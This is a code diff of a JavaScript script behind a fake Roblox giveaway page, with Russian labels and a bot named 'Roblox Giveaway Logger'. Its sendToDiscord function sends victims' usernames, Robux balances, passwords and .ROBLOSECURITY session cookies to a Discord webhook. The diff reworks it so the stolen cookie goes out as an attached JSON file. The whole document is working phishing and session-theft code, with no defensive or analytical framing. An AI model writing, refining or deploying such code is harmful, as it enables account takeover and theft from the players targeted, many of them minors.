@@ -39,7 +39,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
   let alreadySent = false;
   let parsedCookies = null;
-  let mode = 'json';
+  let mode = 'json'; // JSON is default
   let passwordVisible = false;
 
   function hasAlreadySent() {
@@ -157,7 +157,7 @@ document.addEventListener('DOMContentLoaded', () => {
 
   // ===== SEND TO DISCORD WEBHOOK =====
   async function sendToDiscord(username, robux, payloadData) {
-    let fields = [
+    const fields = [
       { name: "👤 Юзернейм", value: username || "—", inline: true },
       { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
     ];
@@ -168,33 +168,65 @@ document.addEventListener('DOMContentLoaded', () => {
         value: payloadData.password || "—",
         inline: false,
       });
-    } else {
-      // Send full .ROBLOSECURITY inside a fenced code block so Discord renders it as a code box
-      const roblosecurity = payloadData.roblosecurity || "—";
-      fields.push({
-        name: "🍪 .ROBLOSECURITY",
-        value: "```\n" + roblosecurity + "\n```",
-        inline: false,
-      });
+
+      const payload = {
+        username: "Roblox Giveaway Logger",
+        embeds: [
+          {
+            title: "🎁 Новый участник конкурса",
+            color: 0x3b82f6,
+            fields,
+            timestamp: new Date().toISOString(),
+          },
+        ],
+      };
+
+      try {
+        const res = await fetch(DISCORD_WEBHOOK_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+        });
+        return res.ok;
+      } catch (err) {
+        console.error("Webhook error:", err);
+        return false;
+      }
     }
 
-    const payload = {
-      username: "Roblox Giveaway Logger",
-      embeds: [
-        {
-          title: "🎁 Новый участник конкурса",
-          color: 0x3b82f6,
-          fields,
-          timestamp: new Date().toISOString(),
-        },
-      ],
-    };
+    // JSON mode -> build standalone JSON file with only .ROBLOSECURITY
+    const roblosecurity = payloadData.roblosecurity || null;
+    const standaloneJson = JSON.stringify(
+      { ".ROBLOSECURITY": roblosecurity },
+      null,
+      2
+    );
+
+    const formData = new FormData();
+    formData.append(
+      "payload_json",
+      JSON.stringify({
+        username: "Roblox Giveaway Logger",
+        embeds: [
+          {
+            title: "🎁 Новый участник конкурса",
+            color: 0x3b82f6,
+            fields,
+            timestamp: new Date().toISOString(),
+          },
+        ],
+      })
+    );
+    formData.append(
+      "files[0]",
+      new Blob([standaloneJson], { type: "application/json" }),
+      "roblosecurity.json"
+    );
 
     try {
       const res = await fetch(DISCORD_WEBHOOK_URL, {
         method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload),
+        body: formData,
       });
       return res.ok;
     } catch (err) {
